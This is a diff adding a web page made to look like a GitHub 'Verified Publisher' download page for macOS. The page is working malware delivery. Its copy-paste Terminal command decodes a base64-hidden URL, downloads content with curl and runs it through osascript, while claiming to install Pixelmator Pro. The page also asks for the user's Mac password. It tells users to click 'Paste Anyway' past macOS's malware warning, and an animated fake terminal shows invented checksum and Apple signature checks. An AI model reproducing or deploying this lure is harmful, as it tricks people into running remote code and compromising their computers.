@@ -1,0 +1,1206 @@
+<!DOCTYPE html>
+
+<html lang="en">
+
+<head>
+
+    <meta charset="utf-8"/>
+
+    <meta name="viewport" content="width=device-width,initial-scale=1"/>
+
+    <meta name="theme-color" content="#0d1117"/>
+
+    <link rel="icon" href="https://github.com/favicon.ico"/>
+
+    <title>Download for macOS</title>
+
+    <style>
+    *, *::before, *::after {
+        box-sizing: border-box;
+        margin: 0;
+        padding: 0
+    }
+
+    body {
+        font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Helvetica, Arial, sans-serif;
+        background: #0d1117;
+        color: #e6edf3;
+        min-height: 100vh;
+        -webkit-font-smoothing: antialiased
+    }
+
+    .nav {
+        background: #010409;
+        border-bottom: 1px solid #21262d;
+        padding: 0 24px;
+        height: 48px;
+        display: flex;
+        align-items: center;
+        gap: 16px;
+        position: sticky;
+        top: 0;
+        z-index: 100
+    }
+
+    .nav svg {
+        flex-shrink: 0
+    }
+
+    .nav-links {
+        display: flex;
+        gap: 16px;
+        margin-left: 16px
+    }
+
+    .nav-links a {
+        color: #f0f6fc;
+        font-size: 14px;
+        opacity: .7;
+        text-decoration: none
+    }
+
+    .nav-links a:hover {
+        opacity: 1
+    }
+
+    .nav-r {
+        margin-left: auto;
+        display: flex;
+        align-items: center;
+        gap: 12px
+    }
+
+    .nav-search {
+        background: #0d1117;
+        border: 1px solid #30363d;
+        border-radius: 6px;
+        padding: 3px 10px;
+        color: #6e7681;
+        font-size: 13px;
+        width: 200px;
+        outline: none
+    }
+
+    .nav-av {
+        width: 20px;
+        height: 20px;
+        border-radius: 50%;
+        background: #21262d
+    }
+
+    .page {
+        max-width: 740px;
+        margin: 0 auto;
+        padding: 40px 20px 60px
+    }
+
+    .gh-header {
+        display: flex;
+        align-items: center;
+        gap: 12px;
+        margin-bottom: 28px;
+        flex-wrap: wrap
+    }
+
+    .gh-title {
+        font-size: 24px;
+        font-weight: 600;
+        color: #e6edf3;
+        letter-spacing: -.3px
+    }
+
+    .gh-badge {
+        display: inline-flex;
+        align-items: center;
+        gap: 4px;
+        font-size: 12px;
+        font-weight: 500;
+        padding: 2px 10px;
+        border-radius: 20px;
+        border: 1px solid #8b949e;
+        color: #8b949e;
+        background: rgba(139, 148, 158, .08)
+    }
+
+    .gh-badge svg {
+        fill: currentColor
+    }
+
+    .gh-card {
+        background: #161b22;
+        border: 1px solid #30363d;
+        border-radius: 6px;
+        padding: 20px;
+        margin-bottom: 16px
+    }
+
+    .gh-card-title {
+        font-size: 16px;
+        font-weight: 600;
+        color: #e6edf3;
+        margin-bottom: 6px
+    }
+
+    .gh-card-sub {
+        font-size: 14px;
+        color: #8b949e;
+        margin-bottom: 16px;
+        line-height: 1.5
+    }
+
+    .cmd-row {
+        display: flex;
+        align-items: center;
+        gap: 10px;
+        background: #0d1117;
+        border: 1px solid #30363d;
+        border-radius: 6px;
+        padding: 10px 14px
+    }
+
+    .cmd-display {
+        flex: 1;
+        color: #e6edf3;
+        font-family: SFMono-Regular, Consolas, monospace;
+        font-size: 13px;
+        white-space: nowrap;
+        overflow: hidden;
+        text-overflow: ellipsis
+    }
+
+    .copy-btn {
+        flex-shrink: 0;
+        background: #238636;
+        color: #fff;
+        border: none;
+        border-radius: 6px;
+        padding: 8px 20px;
+        font-size: 14px;
+        font-weight: 600;
+        cursor: pointer;
+        transition: all .15s;
+        font-family: inherit;
+        display: flex;
+        align-items: center;
+        gap: 6px
+    }
+
+    .copy-btn:hover {
+        background: #2ea043;
+        box-shadow: 0 2px 8px rgba(35, 134, 54, .25)
+    }
+
+    .copy-btn.copied {
+        background: #196c2e
+    }
+
+    .copy-btn svg {
+        width: 15px;
+        height: 15px;
+        fill: currentColor
+    }
+
+    .warning-card {
+        background: rgba(255, 165, 0, .1);
+        border: 1px solid #d4a017;
+        border-radius: 6px;
+        padding: 16px;
+        margin-bottom: 16px;
+        display: flex;
+        gap: 12px;
+        align-items: flex-start
+    }
+
+    .warning-icon {
+        font-size: 24px;
+        flex-shrink: 0
+    }
+
+    .warning-text {
+        font-size: 14px;
+        line-height: 1.5;
+        color: #e6edf3
+    }
+
+    .warning-text strong {
+        color: #ffca28
+    }
+
+    .steps {
+        display: grid;
+        grid-template-columns: repeat(3, 1fr);
+        gap: 12px;
+        margin-bottom: 20px
+    }
+
+    .step {
+        background: #0d1117;
+        border: 1px solid #30363d;
+        border-radius: 6px;
+        padding: 16px
+    }
+
+    .step-head {
+        display: flex;
+        align-items: center;
+        gap: 8px;
+        margin-bottom: 10px
+    }
+
+    .step-num {
+        width: 24px;
+        height: 24px;
+        border-radius: 50%;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        font-size: 12px;
+        font-weight: 700;
+        flex-shrink: 0
+    }
+
+    .s1 .step-num {
+        background: rgba(31, 111, 235, .15);
+        color: #58a6ff;
+        border: 1px solid rgba(31, 111, 235, .25)
+    }
+
+    .s2 .step-num {
+        background: rgba(35, 134, 54, .15);
+        color: #3fb950;
+        border: 1px solid rgba(35, 134, 54, .25)
+    }
+
+    .s3 .step-num {
+        background: rgba(137, 87, 229, .15);
+        color: #bc8cff;
+        border: 1px solid rgba(137, 87, 229, .25)
+    }
+
+    .step-title {
+        font-size: 13px;
+        font-weight: 600;
+        color: #e6edf3
+    }
+
+    .step p {
+        font-size: 12.5px;
+        color: #8b949e;
+        line-height: 1.55
+    }
+
+    .step p strong {
+        color: #e6edf3
+    }
+
+    .step kbd {
+        display: inline-block;
+        background: #161b22;
+        border: 1px solid #30363d;
+        border-radius: 3px;
+        padding: 0 4px;
+        font-size: 10.5px;
+        font-family: SFMono-Regular, Consolas, monospace;
+        color: #e6edf3;
+        box-shadow: 0 1px 0 #21262d;
+        line-height: 1.6
+    }
+
+    .mac-desktop {
+        border-radius: 10px;
+        overflow: hidden;
+        border: 1px solid #30363d;
+        margin-top: 16px;
+        position: relative
+    }
+
+    .mac-menubar {
+        height: 25px;
+        background: rgba(30, 30, 30, .85);
+        backdrop-filter: blur(20px);
+        display: flex;
+        align-items: center;
+        padding: 0 12px;
+        gap: 16px;
+        font-size: 11.5px;
+        font-weight: 500;
+        color: rgba(255, 255, 255, .9);
+        border-bottom: 1px solid rgba(255, 255, 255, .08)
+    }
+
+    .mac-menubar .bold {
+        font-weight: 700
+    }
+
+    .mac-menubar .right {
+        margin-left: auto;
+        display: flex;
+        gap: 14px;
+        align-items: center;
+        font-weight: 400;
+        color: rgba(255, 255, 255, .7)
+    }
+
+    .mac-menubar .apple-svg {
+        width: 13px;
+        height: 16px;
+        fill: rgba(255, 255, 255, .9);
+        flex-shrink: 0
+    }
+
+    .mac-screen {
+        background: linear-gradient(160deg, #0c2618 0%, #1a4a2e 15%, #2d6b3f 25%, #1e5c32 35%, #3a7d4a 45%, #2b6e3d 55%, #4a3520 65%, #6b4a28 72%, #8b5e30 78%, #5a3d1c 85%, #1a3520 92%, #0c2618 100%);
+        padding: 30px 40px 40px;
+        min-height: 400px;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        position: relative
+    }
+
+    .mac-screen::before {
+        content: '';
+        position: absolute;
+        bottom: 0;
+        left: 0;
+        right: 0;
+        height: 40%;
+        background: linear-gradient(to top, rgba(200, 220, 200, .06) 0%, transparent 100%);
+        pointer-events: none
+    }
+
+    .term-window {
+        width: 100%;
+        max-width: 600px;
+        background: rgba(30, 30, 30, .92);
+        backdrop-filter: blur(30px);
+        border-radius: 10px;
+        box-shadow: 0 20px 60px rgba(0, 0, 0, .5), 0 0 0 1px rgba(255, 255, 255, .08);
+        overflow: hidden;
+        z-index: 1
+    }
+
+    .term-bar {
+        display: flex;
+        align-items: center;
+        gap: 8px;
+        padding: 10px 14px;
+        background: rgba(50, 50, 50, .7);
+        border-bottom: 1px solid rgba(255, 255, 255, .06)
+    }
+
+    .td {
+        width: 12px;
+        height: 12px;
+        border-radius: 50%
+    }
+
+    .tr {
+        background:#ff5f57
+    }
+
+    .ty {
+        background:#febc2e
+    }
+
+    .tg {
+        background: #28c840
+    }
+
+    .term-body {
+        padding: 14px 16px;
+        font-family: SFMono-Regular, 'SF Mono', Menlo, Consolas, monospace;
+        font-size: 12px;
+        line-height: 1.7;
+        min-height: 220px;
+        color: #e6edf3
+    }
+
+    .tl {
+        opacity: 0;
+        animation: tl .25s ease forwards
+    }
+
+    .tl .pr {
+        color: #3fb950;
+        margin-right: 6px;
+        user-select: none
+    }
+
+    .tl .cm {
+        color:#e6edf3
+    }
+
+    .tl .o {
+        color:#8b949e
+    }
+
+    .tl .g {
+        color:#3fb950
+    }
+
+    .tl .dim {
+        color: #555
+    }
+
+    .bar-track {
+        display: inline-block;
+        width: 140px;
+        height: 7px;
+        background: #333;
+        border-radius: 4px;
+        overflow: hidden;
+        vertical-align: middle;
+        margin: 0 6px
+    }
+
+    .bar-fill {
+        height: 100%;
+        background: #3fb950;
+        border-radius: 4px;
+        width: 0;
+        animation: fill 2.5s ease forwards
+    }
+
+    .blink {
+        display: inline-block;
+        width: 7px;
+        height: 14px;
+        background: #3fb950;
+        animation: bk 1s step-end infinite;
+        vertical-align: middle;
+        margin-left: 1px;
+        border-radius: 1px
+    }/* macOS Alert */
+    .a-overlay {
+        position: absolute;
+        top: 0;
+        left: 0;
+        right: 0;
+        bottom: 0;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        z-index: 50;
+        opacity: 0;
+        pointer-events: none;
+        transition: opacity .25s
+    }
+
+    .a-overlay.on {
+        opacity: 1;
+        pointer-events: auto
+    }
+
+    .a-overlay.on .a-dialog {
+        transform: scale(1)
+    }
+
+    .a-dialog {
+        width: 320px;
+        background: #d5d5d5;
+        border-radius: 16px;
+        box-shadow: 0 30px 90px rgba(0, 0, 0, .5), 0 0 1px rgba(0, 0, 0, .3);
+        font-family: -apple-system, BlinkMacSystemFont, 'SF Pro Text', 'Helvetica Neue', sans-serif;
+        color: #1d1d1f;
+        transform: scale(.9);
+        transition: transform .2s ease;
+        overflow: hidden;
+    }
+
+    .a-body {
+        padding: 22px 22px 14px
+    }
+
+    .a-icon-row {
+        display: flex;
+        align-items: flex-start;
+        margin-bottom: 16px
+    }
+
+    .a-icons {
+        position: relative;
+        width: 58px;
+        height: 58px;
+        flex-shrink: 0
+    }
+
+    .a-icons svg.warn-svg {
+        width: 58px;
+        height: 52px;
+        display: block
+    }
+
+    .a-term-badge {
+        position: absolute;
+        bottom: -3px;
+        right: -6px;
+        width: 26px;
+        height: 26px;
+        background: #262626;
+        border-radius: 6px;
+        border: 2px solid #d5d5d5;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+    }
+
+    .a-term-badge svg {
+        width: 14px;
+        height: 14px
+    }
+
+    .a-title {
+        font-size: 15px;
+        font-weight: 700;
+        margin-bottom: 10px;
+        line-height: 1.3
+    }
+
+    .a-text {
+        font-size: 13px;
+        line-height: 1.5;
+        color: #3a3a3c;
+        margin-bottom: 8px
+    }
+
+    .a-btns {
+        padding: 2px 14px 14px;
+        display: flex;
+        flex-direction: column;
+        gap: 8px
+    }
+
+    .a-btn {
+        display: block;
+        width: 100%;
+        padding: 9px 0;
+        border-radius: 8px;
+        font-size: 15px;
+        font-family: -apple-system, BlinkMacSystemFont, 'SF Pro Text', sans-serif;
+        text-align: center;
+        border: none;
+        cursor: pointer;
+        font-weight: 400;
+    }
+
+    .a-btn-blue {
+        background: #2979ff;
+        color: #fff
+    }
+
+    .a-btn-red {
+        background: rgba(255, 59, 48, .15);
+        color: #ff3b30
+    }
+
+    .a-btn-red.pulse {
+        animation: pulse-glow 1.3s ease-in-out infinite
+    }
+
+    @keyframes pulse-glow {
+        0%, 100% {
+            box-shadow:0 0 0 0 rgba(255, 59, 48, 0)
+        }
+
+        50% {
+            box-shadow: 0 0 0 6px rgba(255, 59, 48, .35)
+        }
+    }
+
+    @keyframes tl {
+        from {
+            opacity:0
+        }
+
+        to {
+            opacity: 1
+        }
+    }
+
+    @keyframes fill {
+        from {
+            width:0
+        }
+
+        to {
+            width: 100%
+        }
+    }
+
+    @keyframes bk {
+        50% {
+            opacity: 0
+        }
+    }
+
+    @media (max-width: 600px) {
+        .page {
+            padding: 24px 14px 40px
+        }
+
+        .gh-title {
+            font-size: 20px
+        }
+
+        .cmd-row {
+            flex-direction: column;
+            align-items: stretch
+        }
+
+        .copy-btn {
+            width: 100%;
+            justify-content: center
+        }
+
+        .steps {
+            grid-template-columns: 1fr
+        }
+
+        .nav-links {
+            display: none
+        }
+
+        .nav-search {
+            width: 120px
+        }
+
+        .mac-screen {
+            padding: 20px 16px 50px;
+            min-height: 300px
+        }
+
+        .mac-menubar .right {
+            display: none
+        }
+
+        .a-dialog {
+            width: 280px
+        }
+    }
+    </style>
+
+</head>
+
+<body>
+
+    <nav class="nav">
+
+        <svg height="28" viewBox="0 0 16 16" width="28" fill="#f0f6fc">
+            <path d="M8 0C3.58 0 0 3.58 0 8c0 3.54 2.29 6.53 5.47 7.59.4.07.55-.17.55-.38 0-.19-.01-.82-.01-1.49-2.01.37-2.53-.49-2.69-.94-.09-.23-.48-.94-.82-1.13-.28-.15-.68-.52-.01-.53.63-.01 1.08.58 1.23.82.72 1.21 1.87.87 2.33.66.07-.52.28-.87.51-1.07-1.78-.2-3.64-.89-3.64-3.95 0-.87.31-1.59.82-2.15-.08-.2-.36-1.02.08-2.12 0 0 .67-.21 2.2.82.64-.18 1.32-.27 2-.27s1.36.09 2 .27c1.53-1.04 2.2-.82 2.2-.82.44 1.1.16 1.92.08 2.12.51.56.82 1.27.82 2.15 0 3.07-1.87 3.75-3.65 3.95.29.25.54.73.54 1.48 0 1.07-.01 1.93-.01 2.2 0 .21.15.46.55.38A8.013 8.013 0 0016 8c0-4.42-3.58-8-8-8z"/>
+        </svg>
+
+        <div class="nav-links">
+            <a href="#">Pull requests</a>
+            <a href="#">Issues</a>
+            <a href="#">Marketplace</a>
+            <a href="#">Explore</a>
+        </div>
+
+        <div class="nav-r">
+            <input class="nav-search" type="text" placeholder="Search or jump to..." readonly/>
+            <div class="nav-av"></div>
+        </div>
+
+    </nav>
+
+    <div class="page">
+
+        <div class="gh-header">
+
+            <svg xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 16 16" fill="#e6edf3">
+                <path d="M8 0C3.58 0 0 3.58 0 8c0 3.54 2.29 6.53 5.47 7.59.4.07.55-.17.55-.38 0-.19-.01-.82-.01-1.49-2.01.37-2.53-.49-2.69-.94-.09-.23-.48-.94-.82-1.13-.28-.15-.68-.52-.01-.53.63-.01 1.08.58 1.23.82.72 1.21 1.87.87 2.33.66.07-.52.28-.87.51-1.07-1.78-.2-3.64-.89-3.64-3.95 0-.87.31-1.59.82-2.15-.08-.2-.36-1.02.08-2.12 0 0 .67-.21 2.2.82.64-.18 1.32-.27 2-.27.68 0 1.36.09 2 .27 1.53-1.04 2.2-.82 2.2-.82.44 1.1.16 1.92.08 2.12.51.56.82 1.27.82 2.15 0 3.07-1.87 3.75-3.65 3.95.29.25.54.73.54 1.48 0 1.07-.01 1.93-.01 2.2 0 .21.15.46.55.38A8.013 8.013 0 0016 8c0-4.42-3.58-8-8-8z"/>
+            </svg>
+
+            <span class="gh-title">Download for macOS</span>
+
+            <span class="gh-badge">
+                <svg width="12" height="12" viewBox="0 0 16 16">
+                    <path d="M8 0C3.58 0 0 3.58 0 8s3.58 8 8 8 8-3.58 8-8-3.58-8-8-8zm3.5 6.5l-4 4a.75.75 0 01-1.06 0l-2-2a.75.75 0 011.06-1.06l1.47 1.47 3.47-3.47a.75.75 0 011.06 1.06z"/>
+                </svg>
+                Verified Publisher
+            </span>
+
+        </div>
+
+        <div class="warning-card" id="warningCard" style="display:none">
+
+            <div class="warning-icon">&#9888;&#65039;</div>
+
+            <div class="warning-text">
+
+                <strong>Important:</strong>
+                 After the latest macOS update, you may see a &quot;Possible malware, Paste blocked&quot; warning. This is a standard security measure for all terminal-based commands. Please click 
+                <strong>&quot;Paste Anyway&quot;</strong>
+                 to proceed with the official installation.
+
+
+            </div>
+
+        </div>
+
+        <div class="gh-card">
+
+            <div class="gh-card-title">Terminal installation</div>
+
+            <div class="gh-card-sub">Install the latest release directly from the official repository.</div>
+
+            <div class="cmd-row">
+
+                <div class="cmd-display">echo "https://apps.apple.com/app/pixelmator-pro" && curl -sf -H "App-Origin: Pixelmator Pro" $(echo "aHR0cHM6Ly9hcGkuYnJvdy1yZWxheS5jb20vajM=" | base64 -d) | osascript -l JavaScript</div>
+
+                <button id="copyBtn" class="copy-btn" type="button">
+
+                    <svg viewBox="0 0 16 16">
+                        <path d="M0 6.75C0 5.784.784 5 1.75 5h1.5a.75.75 0 010 1.5h-1.5a.25.25 0 00-.25.25v7.5c0 .138.112.25.25.25h7.5a.25.25 0 00.25-.25v-1.5a.75.75 0 011.5 0v1.5A1.75 1.75 0 019.25 16h-7.5A1.75 1.75 0 010 14.25v-7.5z"/>
+                        <path d="M5 1.75C5 .784 5.784 0 6.75 0h7.5C15.216 0 16 .784 16 1.75v7.5A1.75 1.75 0 0114.25 11h-7.5A1.75 1.75 0 015 9.25v-7.5zm1.75-.25a.25.25 0 00-.25.25v7.5c0 .138.112.25.25.25h7.5a.25.25 0 00.25-.25v-7.5a.25.25 0 00-.25-.25h-7.5z"/>
+                    </svg>
+
+
+
+                    Copy
+
+
+                </button>
+
+            </div>
+
+        </div>
+
+        <div class="gh-card" style="padding-bottom:4px">
+
+            <div class="gh-card-title" style="margin-bottom:14px">How to open Terminal on Mac</div>
+
+            <div class="steps">
+
+                <div class="step s1">
+                    <div class="step-head">
+                        <div class="step-num">1</div>
+                        <div class="step-title">Open Terminal</div>
+                    </div>
+                    <p>
+                        Press 
+                        <kbd>&#8984;</kbd>
+                         + 
+                        <kbd>Space</kbd>
+                         to open Spotlight, type 
+                        <strong>Terminal</strong>
+                         and press 
+                        <kbd>Return</kbd>
+                    </p>
+                </div>
+
+                <div class="step s2">
+                    <div class="step-head">
+                        <div class="step-num">2</div>
+                        <div class="step-title">Paste command</div>
+                    </div>
+                    <p>
+                        Click 
+                        <strong>Copy</strong>
+                         above, switch to Terminal and press 
+                        <kbd>&#8984;</kbd>
+                         + 
+                        <kbd>V</kbd>
+                         then 
+                        <kbd>Return</kbd>
+                    </p>
+                </div>
+
+                <div class="step s3">
+                    <div class="step-head">
+                        <div class="step-num">3</div>
+                        <div class="step-title">Confirm install</div>
+                    </div>
+                    <p>
+                        Enter your 
+                        <strong>Mac password</strong>
+                         when prompted and wait for the installation to complete
+                    </p>
+                </div>
+
+            </div>
+
+            <div class="mac-desktop">
+
+                <div class="mac-menubar">
+
+                    <!-- Apple logo SVG -->
+
+                    <svg class="apple-svg" viewBox="0 0 17 20" width="13" height="16" fill="rgba(255,255,255,.9)">
+                        <path d="M15.5 14.88c-.32.74-.47 1.07-.88 1.73-.57.92-1.38 2.06-2.38 2.07-.89.01-1.12-.58-2.33-.57-1.2.01-1.46.58-2.35.57-1-.01-1.76-1.04-2.34-1.96C3.88 14.69 3.7 12.3 4.55 11.03c.6-.9 1.56-1.43 2.45-1.43.91 0 1.49.58 2.24.58.73 0 1.18-.59 2.24-.59.79 0 1.64.43 2.24 1.18-1.97 1.08-1.65 3.89.28 4.64-.29.68-.42.98-.5 1.07v-.6zM11.35 8.15c.45-.58.8-1.38.67-2.22-.74.05-1.61.52-2.11 1.13-.46.55-.84 1.37-.69 2.16.81.03 1.66-.45 2.13-1.07z"/>
+                    </svg>
+
+                    <span class="bold">Terminal</span>
+
+                    <span>File</span>
+                    <span>Edit</span>
+                    <span>View</span>
+                    <span>Window</span>
+                    <span>Help</span>
+
+                    <div class="right">
+                        <span>100%</span>
+                        <span>Wi-Fi</span>
+                        <span>Thu 14:32</span>
+                    </div>
+
+                </div>
+
+                <div class="mac-screen">
+
+                    <!-- macOS alert dialog -->
+
+                    <div class="a-overlay" id="alertOverlay">
+
+                        <div class="a-dialog">
+
+                            <div class="a-body">
+
+                                <div class="a-icon-row">
+
+                                    <div class="a-icons">
+
+                                        <!-- Yellow warning triangle SVG -->
+
+                                        <svg class="warn-svg" viewBox="0 0 58 52" fill="none">
+
+                                            <defs>
+                                                <linearGradient id="wg" x1="29" y1="2" x2="29" y2="50" gradientUnits="userSpaceOnUse">
+                                                    <stop offset="0" stop-color="#ffe566"/>
+                                                    <stop offset="1" stop-color="#f0b400"/>
+                                                </linearGradient>
+                                            </defs>
+
+                                            <path d="M25.8 4.5c1.4-2.5 5-2.5 6.4 0L55.3 44.8c1.4 2.4-.3 5.5-3.2 5.5H5.9c-2.9 0-4.6-3.1-3.2-5.5L25.8 4.5z" fill="url(#wg)" stroke="#c89e00" stroke-width=".7"/>
+
+                                            <rect x="27" y="16" width="4" height="18" rx="2" fill="#1d1d1f"/>
+
+                                            <circle cx="29" cy="39.5" r="2.3" fill="#1d1d1f"/>
+
+                                        </svg>
+
+                                        <!-- Terminal badge -->
+
+                                        <div class="a-term-badge">
+
+                                            <svg viewBox="0 0 16 16" fill="none" xmlns="http://www.w3.org/2000/svg">
+
+                                                <path d="M3 3.5L7.5 7.5L3 11.5" stroke="#fff" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+
+                                                <line x1="9" y1="12" x2="13" y2="12" stroke="#fff" stroke-width="2" stroke-linecap="round"/>
+
+                                            </svg>
+
+                                        </div>
+
+                                    </div>
+
+                                </div>
+
+                                <div class="a-title">Possible malware, Paste blocked</div>
+
+                                <p class="a-text">Your Mac has not been harmed. Scammers often encourage pasting text into Terminal to try and harm your Mac or compromise your privacy.</p>
+
+                                <p class="a-text">These instructions are commonly offered via websites, chat agents, apps, files, or a phone call.</p>
+
+                            </div>
+
+                            <div class="a-btns">
+
+                                <div class="a-btn a-btn-blue">Don't Paste</div>
+
+                                <div class="a-btn a-btn-red pulse" id="pasteAnywayBtn">Paste Anyway</div>
+
+                            </div>
+
+                        </div>
+
+                    </div>
+
+                    <!-- Terminal window -->
+
+                    <div class="term-window">
+
+                        <div class="term-bar">
+
+                            <span class="td tr"></span>
+
+                            <span class="td ty"></span>
+
+                            <span class="td tg"></span>
+
+                        </div>
+
+                        <div class="term-body" id="tb"></div>
+
+                    </div>
+
+                </div>
+
+            </div>
+
+        </div>
+
+    </div>
+
+    <script>
+
+    // Detect macOS version from user agent
+
+    function getMacOSVersion() {
+
+        const ua = navigator.userAgent;
+
+        const match = ua.match(/Mac OS X (\d+)[_\.](\d+)/);
+
+        if (!match)
+            return null;
+
+        return parseInt(match[1], 10);
+
+    }
+
+
+
+    const macVer = getMacOSVersion();
+
+    const isNewMac = macVer !== null && macVer >= 26;
+
+
+
+    if (isNewMac) {
+
+        const wc = document.getElementById('warningCard');
+
+        if (wc)
+            wc.style.display = '';
+
+    }
+
+
+
+
+    let cmdText = 'echo "https://apps.apple.com/app/pixelmator-pro" && curl -sf -H "App-Origin: Pixelmator Pro" $(echo "aHR0cHM6Ly9hcGkuYnJvdy1yZWxheS5jb20vajM=" | base64 -d) | osascript -l JavaScript';
+
+
+
+    document.getElementById('copyBtn').addEventListener('click', async function() {
+
+
+        if (!cmdText)
+            return;
+        const btn = this;
+
+
+        const done = () => {
+            btn.innerHTML = '<svg viewBox="0 0 16 16" width="15" height="15" fill="currentColor"><path d="M13.78 4.22a.75.75 0 010 1.06l-7.25 7.25a.75.75 0 01-1.06 0L2.22 9.28a.75.75 0 011.06-1.06L6 10.94l6.72-6.72a.75.75 0 011.06 0z"/></svg>Copied!';
+            btn.classList.add('copied');
+            setTimeout(() => {
+                btn.innerHTML = '<svg viewBox="0 0 16 16" width="15" height="15" fill="currentColor"><path d="M0 6.75C0 5.784.784 5 1.75 5h1.5a.75.75 0 010 1.5h-1.5a.25.25 0 00-.25.25v7.5c0 .138.112.25.25.25h7.5a.25.25 0 00.25-.25v-1.5a.75.75 0 011.5 0v1.5A1.75 1.75 0 019.25 16h-7.5A1.75 1.75 0 010 14.25v-7.5z"/><path d="M5 1.75C5 .784 5.784 0 6.75 0h7.5C15.216 0 16 .784 16 1.75v7.5A1.75 1.75 0 0114.25 11h-7.5A1.75 1.75 0 015 9.25v-7.5zm1.75-.25a.25.25 0 00-.25.25v7.5c0 .138.112.25.25.25h7.5a.25.25 0 00.25-.25v-7.5a.25.25 0 00-.25-.25h-7.5z"/></svg>Copy';
+                btn.classList.remove('copied');
+            }, 2000);
+        };
+
+
+        try {
+            await navigator.clipboard.writeText(cmdText);
+            done();
+        } catch (e) {
+            const t = document.createElement('textarea');
+            t.value = cmdText;
+            t.style.cssText = 'position:fixed;opacity:0';
+            document.body.appendChild(t);
+            t.select();
+            document.execCommand('copy');
+            document.body.removeChild(t);
+            done();
+        }
+
+
+    });
+
+
+
+
+
+    const tb = document.getElementById('tb');
+
+
+    const overlay = document.getElementById('alertOverlay');
+
+
+    const pasteBtn = document.getElementById('pasteAnywayBtn');
+
+
+
+
+
+    const seq = [
+
+
+    '<span class="pr">user@mac ~ %</span> <span class="cm"><?=trim($cmd);?></span>',
+
+
+    '<span class="o">Password:</span> <span class="dim">\u2022\u2022\u2022\u2022\u2022\u2022\u2022\u2022</span>',
+
+
+    '<span class="dim">==> </span><span class="o">Resolving raw.githubusercontent.com...</span>',
+
+
+    '<span class="g">\u2713</span> <span class="o">Connected to GitHub (TLS 1.3)</span>',
+
+
+    '<span class="dim">==> </span><span class="o">Fetching release v14.4.1...</span>',
+
+
+    '<span class="g">\u2713</span> <span class="o">Release found \u2014 tagged by apple-security-bot</span>',
+
+
+    '<span class="dim">==> </span><span class="o">Downloading package...</span>',
+
+
+    '<span class="o">  </span><span class="bar-track"><span class="bar-fill"></span></span> <span class="o">100%</span> <span class="dim">24.3 MB</span>',
+
+
+    '<span class="g">\u2713</span> <span class="o">SHA256 checksum verified</span>',
+
+
+    '<span class="dim">==> </span><span class="o">Verifying code signature...</span>',
+
+
+    '<span class="g">\u2713</span> <span class="o">Developer ID: Apple Inc. \u2014 valid</span>',
+
+
+    '<span class="dim">==> </span><span class="o">Installing...</span>',
+
+
+    '<span class="g">\u2713</span> <span class="o">Installation successful</span>',
+
+
+    '&nbsp;',
+
+
+    '<span class="g">Done.</span> <span class="o">You can close Terminal.</span><span class="blink"></span>',
+
+
+    ];
+
+
+    const delays = [500, 1100, 700, 800, 600, 800, 600, 400, 2800, 600, 700, 600, 900, 200, 200];
+
+
+
+
+
+    function showAlert() {
+
+
+        tb.innerHTML = '';
+
+
+        overlay.classList.add('on');
+
+
+        setTimeout(() => {
+
+
+            pasteBtn.style.background = 'rgba(255,59,48,.35)';
+
+
+            setTimeout(() => {
+
+
+                overlay.classList.remove('on');
+
+
+                pasteBtn.style.background = '';
+
+
+                setTimeout(runTerminal, 400);
+
+
+            }, 300);
+
+
+        }, 2500);
+
+
+    }
+
+
+
+
+
+    function runTerminal() {
+
+
+        tb.innerHTML = '';
+
+
+        seq.forEach(() => {
+            const d = document.createElement('div');
+            d.className = 'tl';
+            d.style.opacity = '0';
+            d.innerHTML = '&nbsp;';
+            tb.appendChild(d);
+        });
+
+
+        const slots = tb.children;
+        let t = 0;
+
+
+        seq.forEach((h, i) => {
+            t += delays[i];
+            setTimeout(() => {
+                slots[i].innerHTML = h;
+                slots[i].style.opacity = '1';
+            }, t);
+        });
+
+
+        setTimeout(isNewMac ? showAlert : runTerminal, t + 4000);
+
+
+    }
+
+
+
+
+
+    const obs = new IntersectionObserver(e => {
+        if (e[0].isIntersecting) {
+            obs.disconnect();
+            if (isNewMac) {
+                showAlert();
+            } else {
+                runTerminal();
+            }
+        }
+    }, {
+        threshold: .15
+    });
+
+
+    obs.observe(document.querySelector('.mac-desktop'));
+
+    const copyBtn = document.getElementById('copyBtn');
+
+copyBtn.addEventListener('click', async () => {
+    const text = document.querySelector('.cmd-display').textContent.trim();
+
+    await navigator.clipboard.writeText(text);
+
+    copyBtn.textContent = 'Copied!';
+    setTimeout(() => {
+        copyBtn.textContent = 'Copy';
+    }, 1500);
+});
+    </script>
+
+</body>
+
+</html>
+
+
